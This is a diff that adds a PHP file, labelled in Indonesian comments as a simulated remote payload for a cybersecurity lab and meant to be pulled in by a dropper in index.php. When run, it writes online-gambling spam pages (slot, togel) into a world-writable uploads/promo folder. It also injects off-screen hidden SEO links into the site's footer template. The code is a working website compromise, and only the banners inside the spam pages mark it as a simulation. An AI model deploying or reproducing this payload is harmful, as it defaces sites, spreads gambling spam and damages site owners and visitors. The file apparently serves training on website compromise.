@@ -1,0 +1,93 @@
+<?php
+/**
+ * SIMULASI PAYLOAD REMOTE - Untuk Lab Edukasi Keamanan Siber
+ * 
+ * File ini mensimulasikan apa yang biasanya di-host di:
+ * https://raw.githubusercontent.com/attacker/repo/main/payload.txt
+ * 
+ * Ketika file ini di-include atau di-eval oleh dropper di index.php,
+ * ia akan membuat folder dan file konten judi online secara otomatis.
+ */
+
+// === KONFIGURASI PAYLOAD ===
+$target_dir = __DIR__ . '/uploads/promo';
+$pages = array(
+    'index.html' => '
+<!DOCTYPE html>
+<html>
+<head>
+    <title>PROMO SPESIAL - Slot Gacor 2026</title>
+    <style>
+        body { background: #1a0033; color: #ffd700; font-family: Arial; text-align: center; padding: 50px; }
+        h1 { font-size: 48px; text-shadow: 0 0 20px #ff00ff; animation: glow 1s infinite alternate; }
+        @keyframes glow { from { text-shadow: 0 0 20px #ff00ff; } to { text-shadow: 0 0 40px #ff0000; } }
+        .cta { background: linear-gradient(45deg, #ff0000, #ff6600); color: white; padding: 20px 40px; font-size: 24px; border: none; border-radius: 10px; cursor: pointer; margin: 20px; display: inline-block; text-decoration: none; }
+        .marquee { color: #00ff00; font-size: 18px; }
+    </style>
+</head>
+<body>
+    <p class="marquee">*** SELAMAT DATANG DI SITUS SIMULASI - INI BUKAN SITUS JUDI ASLI ***</p>
+    <h1>SLOT GACOR 2026</h1>
+    <p style="font-size: 24px;">Maxwin Hari Ini! RTP 99.9%</p>
+    <a href="#" class="cta">🔥 DAFTAR SEKARANG 🔥</a>
+    <a href="#" class="cta" style="background: linear-gradient(45deg, #0066ff, #00ccff);">💰 CLAIM BONUS 💰</a>
+    <br><br>
+    <p style="color: #666; font-size: 11px;">⚠️ FILE INI ADALAH BAGIAN DARI SIMULASI LAB KEAMANAN SIBER ⚠️</p>
+</body>
+</html>',
+
+    'slot.html' => '
+<!DOCTYPE html>
+<html>
+<head><title>Slot Online Terpercaya</title></head>
+<body style="background:#000;color:#0f0;text-align:center;padding:40px;font-family:monospace;">
+    <h1>DAFTAR SLOT ONLINE</h1>
+    <p>Pragmatic Play | PG Soft | Habanero</p>
+    <p>Deposit minimal 10rb!</p>
+    <p style="color:#666;font-size:10px;">⚠️ SIMULASI LAB KEAMANAN ⚠️</p>
+</body>
+</html>',
+
+    'togel.html' => '
+<!DOCTYPE html>
+<html>
+<head><title>Togel Hari Ini</title></head>
+<body style="background:#1a1a2e;color:#e94560;text-align:center;padding:40px;font-family:Arial;">
+    <h1>PREDIKSI TOGEL HARI INI</h1>
+    <p style="font-size:48px;color:#ffd700;">4D: 1234</p>
+    <p>Pasaran: SGP | HK | Sydney</p>
+    <p style="color:#666;font-size:10px;">⚠️ SIMULASI LAB KEAMANAN ⚠️</p>
+</body>
+</html>'
+);
+
+// === EKSEKUSI: Buat folder dan file ===
+if (!is_dir($target_dir)) {
+    @mkdir($target_dir, 0777, true);
+}
+
+foreach ($pages as $filename => $content) {
+    $filepath = $target_dir . '/' . $filename;
+    if (!file_exists($filepath)) {
+        file_put_contents($filepath, $content);
+    }
+}
+
+// === INJECT HIDDEN SEO LINKS KE FOOTER ===
+$footer_file = __DIR__ . '/application/views/templates/footer.php';
+$seo_marker = '<!-- seo-payload -->';
+$footer_content = file_get_contents($footer_file);
+
+if (strpos($footer_content, $seo_marker) === false) {
+    $seo_links = "\n" . $seo_marker . "\n";
+    $seo_links .= '<div style="position:absolute;left:-9999px;overflow:hidden;height:1px;">' . "\n";
+    $seo_links .= '  <a href="/uploads/promo/index.html">Slot Gacor Hari Ini</a>' . "\n";
+    $seo_links .= '  <a href="/uploads/promo/slot.html">Daftar Slot Online Terpercaya</a>' . "\n";
+    $seo_links .= '  <a href="/uploads/promo/togel.html">Prediksi Togel Akurat</a>' . "\n";
+    $seo_links .= '</div>' . "\n";
+    
+    // Sisipkan sebelum tag </body>
+    $footer_content = str_replace('</body>', $seo_links . '</body>', $footer_content);
+    file_put_contents($footer_file, $footer_content);
+}
+?>
